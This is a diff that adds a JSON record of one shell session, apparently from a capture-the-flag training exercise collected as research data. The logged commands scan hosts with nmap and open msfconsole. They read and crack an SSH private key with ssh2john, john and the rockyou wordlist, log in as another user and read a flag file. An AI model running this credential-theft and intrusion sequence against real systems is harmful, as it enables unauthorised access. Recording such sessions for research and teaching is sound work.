@@ -1,0 +1,344 @@
+{
+ "session_id": "svabensky-Locust_3302_2020-07-15_sandbox-92-0",
+ "user": "",
+ "src_ip": "",
+ "src_port": 0,
+ "started_epoch": 1594804777.090677,
+ "mode": "exec",
+ "commands": [
+  {
+   "index": 0,
+   "text": "nmap 172.181.1.5 -p-",
+   "t_start": 0.0,
+   "t_enter": 0.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 1,
+   "text": "nmap 172.181.1.5 -p- -Pn",
+   "t_start": 6.982738971710205,
+   "t_enter": 6.982738971710205,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 2,
+   "text": "nmap 172.18.1.5 -p-",
+   "t_start": 15.558276891708374,
+   "t_enter": 15.558276891708374,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 3,
+   "text": "nmap 172.18.1.5 -p- -A",
+   "t_start": 44.50297689437866,
+   "t_enter": 44.50297689437866,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 4,
+   "text": "msfconsole",
+   "t_start": 177.0721559524536,
+   "t_enter": 177.0721559524536,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 5,
+   "text": "ip a",
+   "t_start": 263.4860579967499,
+   "t_enter": 263.4860579967499,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 6,
+   "text": "nmap 172.18.1.5/12 -p-",
+   "t_start": 572.7203569412231,
+   "t_enter": 572.7203569412231,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 7,
+   "text": "nmap 172.18.1.5/24 -p-",
+   "t_start": 1011.4505360126495,
+   "t_enter": 1011.4505360126495,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 8,
+   "text": "nmap 172.18.1.2",
+   "t_start": 1334.4945590496063,
+   "t_enter": 1334.4945590496063,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 9,
+   "text": "ip a",
+   "t_start": 1413.654386997223,
+   "t_enter": 1413.654386997223,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 10,
+   "text": "ip route",
+   "t_start": 1420.886300086975,
+   "t_enter": 1420.886300086975,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 11,
+   "text": "nmap 81.2.195.254",
+   "t_start": 1787.1279299259186,
+   "t_enter": 1787.1279299259186,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 12,
+   "text": "curl 81.2.195.254",
+   "t_start": 1829.6860139369965,
+   "t_enter": 1829.6860139369965,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 13,
+   "text": "ping 10.1.18.22",
+   "t_start": 1864.2283730506897,
+   "t_enter": 1864.2283730506897,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 14,
+   "text": "nmap 10.1.18.22",
+   "t_start": 1868.6412179470062,
+   "t_enter": 1868.6412179470062,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 15,
+   "text": "nmap 10.1.17.4",
+   "t_start": 1891.1430850028992,
+   "t_enter": 1891.1430850028992,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 16,
+   "text": "cd .ssh",
+   "t_start": 1977.7367949485779,
+   "t_enter": 1977.7367949485779,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 17,
+   "text": "ls",
+   "t_start": 1978.0938000679016,
+   "t_enter": 1978.0938000679016,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 18,
+   "text": "cat id_rsa",
+   "t_start": 1982.1106169223785,
+   "t_enter": 1982.1106169223785,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 19,
+   "text": "john id_rsa",
+   "t_start": 1989.4406509399414,
+   "t_enter": 1989.4406509399414,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 20,
+   "text": "ssh2john",
+   "t_start": 2014.3117389678955,
+   "t_enter": 2014.3117389678955,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 21,
+   "text": "locate ssh2john",
+   "t_start": 2017.2115640640259,
+   "t_enter": 2017.2115640640259,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 22,
+   "text": "cd",
+   "t_start": 2021.2049689292908,
+   "t_enter": 2021.2049689292908,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 23,
+   "text": "python ssh2john.py",
+   "t_start": 2023.5540959835052,
+   "t_enter": 2023.5540959835052,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 24,
+   "text": "python ssh2john.py .ssh/id_rsa",
+   "t_start": 2026.9476590156555,
+   "t_enter": 2026.9476590156555,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 25,
+   "text": "python ssh2john.py .ssh/id_rsa > eve",
+   "t_start": 2039.1035869121552,
+   "t_enter": 2039.1035869121552,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 26,
+   "text": "john eve",
+   "t_start": 2042.9301540851593,
+   "t_enter": 2042.9301540851593,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 27,
+   "text": "locate rockyou",
+   "t_start": 2056.803332090378,
+   "t_enter": 2056.803332090378,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 28,
+   "text": "john eve --wordlist=/usr/share/wordlists/rockyou.txt",
+   "t_start": 2071.658830881119,
+   "t_enter": 2071.658830881119,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 29,
+   "text": "ls",
+   "t_start": 2110.6232810020447,
+   "t_enter": 2110.6232810020447,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 30,
+   "text": "ssh eve@10.1.17.4",
+   "t_start": 2135.5944180488586,
+   "t_enter": 2135.5944180488586,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 31,
+   "text": "chmod 600 .ssh/id_rsa",
+   "t_start": 2147.272280931473,
+   "t_enter": 2147.272280931473,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 32,
+   "text": "ssh eve@10.1.17.4",
+   "t_start": 2148.7466418743134,
+   "t_enter": 2148.7466418743134,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 33,
+   "text": "ls -la",
+   "t_start": 2212.2931859493256,
+   "t_enter": 2212.2931859493256,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 34,
+   "text": "cd top-secret/",
+   "t_start": 2214.483742952347,
+   "t_enter": 2214.483742952347,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 35,
+   "text": "ls",
+   "t_start": 2214.9174420833588,
+   "t_enter": 2214.9174420833588,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 36,
+   "text": "cat flag.txt",
+   "t_start": 2216.4894440174103,
+   "t_enter": 2216.4894440174103,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  }
+ ],
+ "label": "human"
+}
